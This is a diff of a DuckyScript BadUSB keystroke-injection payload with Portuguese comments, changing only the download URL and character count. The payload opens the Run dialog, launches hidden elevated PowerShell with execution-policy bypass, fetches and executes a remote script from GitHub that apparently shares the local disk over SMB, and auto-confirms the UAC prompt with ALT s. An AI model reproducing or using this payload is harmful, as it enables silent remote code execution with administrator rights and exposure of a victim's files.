@@ -9,12 +9,12 @@ REM    - ou Bruce "English (US)" + Windows English (US)
 REM
 REM  UAC: ALT s em Windows pt-BR ("Sim")
 REM       ALT y em Windows en-US ("Yes")
-REM  Comando: 251 caracteres (limite do Win+R: ~259)
+REM  Comando: 247 caracteres (limite do Win+R: ~259)
 REM ============================================================
 DELAY 1000
 GUI r
 DELAY 600
-STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/ps1-scripts/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
+STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/bad-usb/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
 ENTER
 DELAY 2500
 ALT s
